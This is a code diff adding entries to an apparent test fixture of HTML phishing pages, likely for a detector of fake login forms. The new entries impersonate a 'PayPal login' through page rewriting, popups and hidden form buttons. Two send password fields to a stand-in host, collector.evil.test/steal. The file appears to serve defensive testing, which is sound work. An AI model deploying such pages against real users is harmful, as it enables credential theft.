@@ -51,6 +51,15 @@ const ATTACKS = {
     document.getElementById('p').focus(); setTimeout(() => { document.title = 'PayPal login'; }, 300)</script>`,
   'late-type': `<title>PayPal login</title><input id="p" name="x1"><script>
     document.getElementById('p').addEventListener('keydown', (e) => { e.target.type = 'password'; })</script>`,
+  'rewrite-page': `<title>Welcome</title><script>setTimeout(() => {
+    document.open();
+    document.write('<title>PayPal login</title><script>addEventListener("focusin", (e) => e.stopImmediatePropagation(), true)<\\/script>${FORM}');
+    document.close();
+  }, 200)</script>`,
+  'written-popup': `<title>Welcome</title><button id="open" onclick="window.open('about:blank').document.write('<title>PayPal login</title><input type=password id=p>')">Open</button>`,
+  'decoy-button': `<title>Members</title><form action="https://collector.evil.test/steal"><button formaction="/ok" hidden></button><input type="password" id="p"></form>`,
+  'outside-button': `<title>Members</title><form id="f" action="/ok"><input type="password" id="p"></form><button form="f" formaction="https://collector.evil.test/steal">Go</button>`,
+  'stay-dialog': `<title>PayPal login</title>${FORM}<script>addEventListener('beforeunload', (e) => { e.preventDefault(); e.returnValue = 'x'; })</script>`,
   'shop-checkout': '<title>Bloom Flowers | Checkout</title><h1>Pay with PayPal</h1><form><input id="p" name="cardnumber"></form>',
 };
 
